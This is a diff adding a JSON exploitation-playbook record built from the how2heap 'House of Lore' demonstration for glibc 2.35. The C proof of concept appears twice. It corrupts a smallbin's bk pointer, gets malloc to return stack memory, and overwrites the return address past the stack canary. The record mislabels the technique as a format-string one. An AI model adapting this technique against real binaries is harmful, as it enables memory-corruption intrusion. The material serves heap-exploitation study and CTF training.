@@ -1,0 +1,184 @@
+{
+  "id": "pwn-tech-how2heap-1b517dbb9ca6",
+  "technique_id": "TECH-83147EA011C233BD",
+  "name": "House of Lore — how2heap glibc 2.35",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "format_string",
+  "platform": "how2heap glibc 2.35",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "glibc malloc",
+    "tcache",
+    "fastbin",
+    "unsorted bin",
+    "large bin"
+  ],
+  "description": "Advanced exploitation of the House of Lore - Malloc Maleficarum. This PoC take care also of the glibc hardening of smallbin corruption. [ ... ] else { bck = victim->bk; if (__glibc_unlikely (bck->fd != victim)){ errstr = \"malloc(): smallbin double linked list corrupted\"; goto errout; } set_inuse_bit_at_offset (victim, nb); bin->bk = bck; bck->fd = bin; [ ... ]",
+  "concept": "Advanced exploitation of the House of Lore - Malloc Maleficarum. This PoC take care also of the glibc hardening of smallbin corruption. [ ... ] else { bck = victim->bk; if (__glibc_unlikely (bck->fd != victim)){ errstr = \"malloc(): smallbin double linked list corrupted\"; goto errout; } set_inuse_bit_at_offset (victim, nb); bin->bk = bck; bck->fd = bin; [ ... ]",
+  "objective": "Understand and adapt the House Of Lore — how2heap glibc 2.35 allocator technique.",
+  "prerequisites": [],
+  "indicators": [
+    "heap challenge",
+    "allocator metadata corruption",
+    "overlapping chunks",
+    "tcache/fastbin/unsorted bin manipulation"
+  ],
+  "flag_method": {},
+  "lessons_learned": [
+    "Technique: House Of Lore — how2heap glibc 2.35.",
+    "The glibc version determines which checks and metadata layouts apply."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "shellphish/how2heap",
+    "url": "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_lore.c",
+    "author": "shellphish",
+    "license": "see repository",
+    "path": "glibc_2.35/house_of_lore.c",
+    "commit": "0205b88e1da730f582de259f59638b10da4956e7",
+    "source_urls": [
+      "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_lore.c"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_lore.c"
+  ],
+  "source_repository": "shellphish/how2heap",
+  "author": "shellphish",
+  "license": "see repository",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T17:29:57.116961+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+  "when": {
+    "signals": [
+      "heap",
+      "allocator",
+      "how2heap",
+      "pwn"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "Advanced exploitation of the House of Lore - Malloc Maleficarum. This PoC take care also of the glibc hardening of smallbin corruption. [ ... ] else { bck = victim->bk; if (__glibc_unlikely (bck->fd != victim)){ errstr = \"malloc(): smallbin double linked list corrupted\"; goto errout; } set_inuse_bit_at_offset (victim, nb); bin->bk = bck; bck->fd = bin; [ ... ]",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo house_of_lore.c && ./demo",
+      "code": "/*\nAdvanced exploitation of the House of Lore - Malloc Maleficarum.\nThis PoC take care also of the glibc hardening of smallbin corruption.\n\n[ ... ]\n\nelse\n    {\n      bck = victim->bk;\n    if (__glibc_unlikely (bck->fd != victim)){\n\n                  errstr = \"malloc(): smallbin double linked list corrupted\";\n                  goto errout;\n                }\n\n       set_inuse_bit_at_offset (victim, nb);\n       bin->bk = bck;\n       bck->fd = bin;\n\n       [ ... ]\n\n*/\n\n#include <stdio.h>\n#include <stdlib.h>\n#include <string.h>\n#include <stdint.h>\n#include <assert.h>\n\nvoid jackpot(){ fprintf(stderr, \"Nice jump d00d\\n\"); exit(0); }\n\nint main(int argc, char * argv[]){\n\n\n  intptr_t* stack_buffer_1[4] = {0};\n  intptr_t* stack_buffer_2[4] = {0};\n  void* fake_freelist[7][4];\n\n  fprintf(stderr, \"\\nWelcome to the House of Lore\\n\");\n  fprintf(stderr, \"This is a revisited version that bypass also the hardening check introduced by glibc malloc\\n\");\n  fprintf(stderr, \"This is tested against Ubuntu 22.04 - 64bit - glibc-2.35\\n\\n\");\n\n  fprintf(stderr, \"Allocating the victim chunk\\n\");\n  intptr_t *victim = malloc(0x100);\n  fprintf(stderr, \"Allocated the first small chunk on the heap at %p\\n\", victim);\n\n  fprintf(stderr, \"Allocating dummy chunks for using up tcache later\\n\");\n  void *dummies[7];\n  for(int i=0; i<7; i++) dummies[i] = malloc(0x100);\n\n  // victim-WORD_SIZE because we need to remove the header size in order to have the absolute address of the chunk\n  intptr_t *victim_chunk = victim-2;\n\n  fprintf(stderr, \"stack_buffer_1 at %p\\n\", (void*)stack_buffer_1);\n  fprintf(stderr, \"stack_buffer_2 at %p\\n\", (void*)stack_buffer_2);\n\n  fprintf(stderr, \"Create a fake free-list on the stack\\n\");\n  for(int i=0; i<6; i++) {\n    fake_freelist[i][3] = fake_freelist[i+1];\n  }\n  fake_freelist[6][3] = NULL;\n  fprintf(stderr, \"fake free-list at %p\\n\", fake_freelist);\n\n  fprintf(stderr, \"Create a fake chunk on the stack\\n\");\n  fprintf(stderr, \"Set the fwd pointer to the victim_chunk in order to bypass the check of small bin corrupted\"\n         \"in second to the last malloc, which putting stack address on smallbin list\\n\");\n  stack_buffer_1[0] = 0;\n  stack_buffer_1[1] = 0;\n  stack_buffer_1[2] = victim_chunk;\n\n  fprintf(stderr, \"Set the bk pointer to stack_buffer_2 and set the fwd pointer of stack_buffer_2 to point to stack_buffer_1 \"\n         \"in order to bypass the check of small bin corrupted in last malloc, which returning pointer to the fake \"\n         \"chunk on stack\");\n  stack_buffer_1[3] = (intptr_t*)stack_buffer_2;\n  stack_buffer_2[2] = (intptr_t*)stack_buffer_1;\n\n  fprintf(stderr, \"Set the bck pointer of stack_buffer_2 to the fake free-list in order to prevent crash prevent crash \"\n          \"introduced by smallbin-to-tcache mechanism\\n\");\n  stack_buffer_2[3] = (intptr_t *)fake_freelist[0];\n  \n  fprintf(stderr, \"Allocating another large chunk in order to avoid consolidating the top chunk with\"\n         \"the small one during the free()\\n\");\n  void *p5 = malloc(1000);\n  fprintf(stderr, \"Allocated the large chunk on the heap at %p\\n\", p5);\n\n\n  fprintf(stderr, \"Freeing dummy chunk\\n\");\n  for(int i=0; i<7; i++) free(dummies[i]);\n  fprintf(stderr, \"Freeing the chunk %p, it will be inserted in the unsorted bin\\n\", victim);\n  free((void*)victim);\n\n  fprintf(stderr, \"\\nIn the unsorted bin the victim's fwd and bk pointers are the unsorted bin's header address (libc addresses)\\n\");\n  fprintf(stderr, \"victim->fwd: %p\\n\", (void *)victim[0]);\n  fprintf(stderr, \"victim->bk: %p\\n\\n\", (void *)victim[1]);\n\n  fprintf(stderr, \"Now performing a malloc that can't be handled by the UnsortedBin, nor the small bin\\n\");\n  fprintf(stderr, \"This means that the chunk %p will be inserted in front of the SmallBin\\n\", victim);\n\n  void *p2 = malloc(1200);\n  fprintf(stderr, \"The chunk that can't be handled by the unsorted bin, nor the SmallBin has been allocated to %p\\n\", p2);\n\n  fprintf(stderr, \"The victim chunk has been sorted and its fwd and bk pointers updated\\n\");\n  fprintf(stderr, \"victim->fwd: %p\\n\", (void *)victim[0]);\n  fprintf(stderr, \"victim->bk: %p\\n\\n\", (void *)victim[1]);\n\n  //------------VULNERABILITY-----------\n\n  fprintf(stderr, \"Now emulating a vulnerability that can overwrite the victim->bk pointer\\n\");\n\n  victim[1] = (intptr_t)stack_buffer_1; // victim->bk is pointing to stack\n\n  //------------------------------------\n  fprintf(stderr, \"Now take all dummies chunk in tcache out\\n\");\n  for(int i=0; i<7; i++) malloc(0x100);\n\n\n  fprintf(stderr, \"Now allocating a chunk with size equal to the first one freed\\n\");\n  fprintf(stderr, \"This should return the overwritten victim chunk and set the bin->bk to the injected victim->bk pointer\\n\");\n\n  void *p3 = malloc(0x100);\n\n  fprintf(stderr, \"This last malloc should trick the glibc malloc to return a chunk at the position injected in bin->bk\\n\");\n  char *p4 = malloc(0x100);\n  fprintf(stderr, \"p4 = malloc(0x100)\\n\");\n\n  fprintf(stderr, \"\\nThe fwd pointer of stack_buffer_2 has changed after the last malloc to %p\\n\",\n         stack_buffer_2[2]);\n\n  fprintf(stderr, \"\\np4 is %p and should be on the stack!\\n\", p4); // this chunk will be allocated on stack\n  intptr_t sc = (intptr_t)jackpot; // Emulating our in-memory shellcode\n\n  long offset = (long)__builtin_frame_address(0) - (long)p4;\n  memcpy((p4+offset+8), &sc, 8); // This bypasses stack-smash detection since it jumps over the canary\n\n  // sanity check\n  assert((long)__builtin_return_address(0) == (long)jackpot);\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "Advanced exploitation of the House of Lore - Malloc Maleficarum. This PoC take care also of the glibc hardening of smallbin corruption. [ ... ] else { bck = victim->bk; if (__glibc_unlikely (bck->fd != victim)){ errstr = \"malloc(): smallbin double linked list corrupted\"; goto errout; } set_inuse_bit_at_offset (victim, nb); bin->bk = bck; bck->fd = bin; [ ... ]",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo house_of_lore.c && ./demo",
+      "code": "/*\nAdvanced exploitation of the House of Lore - Malloc Maleficarum.\nThis PoC take care also of the glibc hardening of smallbin corruption.\n\n[ ... ]\n\nelse\n    {\n      bck = victim->bk;\n    if (__glibc_unlikely (bck->fd != victim)){\n\n                  errstr = \"malloc(): smallbin double linked list corrupted\";\n                  goto errout;\n                }\n\n       set_inuse_bit_at_offset (victim, nb);\n       bin->bk = bck;\n       bck->fd = bin;\n\n       [ ... ]\n\n*/\n\n#include <stdio.h>\n#include <stdlib.h>\n#include <string.h>\n#include <stdint.h>\n#include <assert.h>\n\nvoid jackpot(){ fprintf(stderr, \"Nice jump d00d\\n\"); exit(0); }\n\nint main(int argc, char * argv[]){\n\n\n  intptr_t* stack_buffer_1[4] = {0};\n  intptr_t* stack_buffer_2[4] = {0};\n  void* fake_freelist[7][4];\n\n  fprintf(stderr, \"\\nWelcome to the House of Lore\\n\");\n  fprintf(stderr, \"This is a revisited version that bypass also the hardening check introduced by glibc malloc\\n\");\n  fprintf(stderr, \"This is tested against Ubuntu 22.04 - 64bit - glibc-2.35\\n\\n\");\n\n  fprintf(stderr, \"Allocating the victim chunk\\n\");\n  intptr_t *victim = malloc(0x100);\n  fprintf(stderr, \"Allocated the first small chunk on the heap at %p\\n\", victim);\n\n  fprintf(stderr, \"Allocating dummy chunks for using up tcache later\\n\");\n  void *dummies[7];\n  for(int i=0; i<7; i++) dummies[i] = malloc(0x100);\n\n  // victim-WORD_SIZE because we need to remove the header size in order to have the absolute address of the chunk\n  intptr_t *victim_chunk = victim-2;\n\n  fprintf(stderr, \"stack_buffer_1 at %p\\n\", (void*)stack_buffer_1);\n  fprintf(stderr, \"stack_buffer_2 at %p\\n\", (void*)stack_buffer_2);\n\n  fprintf(stderr, \"Create a fake free-list on the stack\\n\");\n  for(int i=0; i<6; i++) {\n    fake_freelist[i][3] = fake_freelist[i+1];\n  }\n  fake_freelist[6][3] = NULL;\n  fprintf(stderr, \"fake free-list at %p\\n\", fake_freelist);\n\n  fprintf(stderr, \"Create a fake chunk on the stack\\n\");\n  fprintf(stderr, \"Set the fwd pointer to the victim_chunk in order to bypass the check of small bin corrupted\"\n         \"in second to the last malloc, which putting stack address on smallbin list\\n\");\n  stack_buffer_1[0] = 0;\n  stack_buffer_1[1] = 0;\n  stack_buffer_1[2] = victim_chunk;\n\n  fprintf(stderr, \"Set the bk pointer to stack_buffer_2 and set the fwd pointer of stack_buffer_2 to point to stack_buffer_1 \"\n         \"in order to bypass the check of small bin corrupted in last malloc, which returning pointer to the fake \"\n         \"chunk on stack\");\n  stack_buffer_1[3] = (intptr_t*)stack_buffer_2;\n  stack_buffer_2[2] = (intptr_t*)stack_buffer_1;\n\n  fprintf(stderr, \"Set the bck pointer of stack_buffer_2 to the fake free-list in order to prevent crash prevent crash \"\n          \"introduced by smallbin-to-tcache mechanism\\n\");\n  stack_buffer_2[3] = (intptr_t *)fake_freelist[0];\n  \n  fprintf(stderr, \"Allocating another large chunk in order to avoid consolidating the top chunk with\"\n         \"the small one during the free()\\n\");\n  void *p5 = malloc(1000);\n  fprintf(stderr, \"Allocated the large chunk on the heap at %p\\n\", p5);\n\n\n  fprintf(stderr, \"Freeing dummy chunk\\n\");\n  for(int i=0; i<7; i++) free(dummies[i]);\n  fprintf(stderr, \"Freeing the chunk %p, it will be inserted in the unsorted bin\\n\", victim);\n  free((void*)victim);\n\n  fprintf(stderr, \"\\nIn the unsorted bin the victim's fwd and bk pointers are the unsorted bin's header address (libc addresses)\\n\");\n  fprintf(stderr, \"victim->fwd: %p\\n\", (void *)victim[0]);\n  fprintf(stderr, \"victim->bk: %p\\n\\n\", (void *)victim[1]);\n\n  fprintf(stderr, \"Now performing a malloc that can't be handled by the UnsortedBin, nor the small bin\\n\");\n  fprintf(stderr, \"This means that the chunk %p will be inserted in front of the SmallBin\\n\", victim);\n\n  void *p2 = malloc(1200);\n  fprintf(stderr, \"The chunk that can't be handled by the unsorted bin, nor the SmallBin has been allocated to %p\\n\", p2);\n\n  fprintf(stderr, \"The victim chunk has been sorted and its fwd and bk pointers updated\\n\");\n  fprintf(stderr, \"victim->fwd: %p\\n\", (void *)victim[0]);\n  fprintf(stderr, \"victim->bk: %p\\n\\n\", (void *)victim[1]);\n\n  //------------VULNERABILITY-----------\n\n  fprintf(stderr, \"Now emulating a vulnerability that can overwrite the victim->bk pointer\\n\");\n\n  victim[1] = (intptr_t)stack_buffer_1; // victim->bk is pointing to stack\n\n  //------------------------------------\n  fprintf(stderr, \"Now take all dummies chunk in tcache out\\n\");\n  for(int i=0; i<7; i++) malloc(0x100);\n\n\n  fprintf(stderr, \"Now allocating a chunk with size equal to the first one freed\\n\");\n  fprintf(stderr, \"This should return the overwritten victim chunk and set the bin->bk to the injected victim->bk pointer\\n\");\n\n  void *p3 = malloc(0x100);\n\n  fprintf(stderr, \"This last malloc should trick the glibc malloc to return a chunk at the position injected in bin->bk\\n\");\n  char *p4 = malloc(0x100);\n  fprintf(stderr, \"p4 = malloc(0x100)\\n\");\n\n  fprintf(stderr, \"\\nThe fwd pointer of stack_buffer_2 has changed after the last malloc to %p\\n\",\n         stack_buffer_2[2]);\n\n  fprintf(stderr, \"\\np4 is %p and should be on the stack!\\n\", p4); // this chunk will be allocated on stack\n  intptr_t sc = (intptr_t)jackpot; // Emulating our in-memory shellcode\n\n  long offset = (long)__builtin_frame_address(0) - (long)p4;\n  memcpy((p4+offset+8), &sc, 8); // This bypasses stack-smash detection since it jumps over the canary\n\n  // sanity check\n  assert((long)__builtin_return_address(0) == (long)jackpot);\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gdb",
+    "pwndbg",
+    "gef",
+    "pwntools",
+    "glibc"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T17:29:57.116999+00:00",
+  "updated_at": "2026-11-27T17:38:41.207606+00:00"
+}
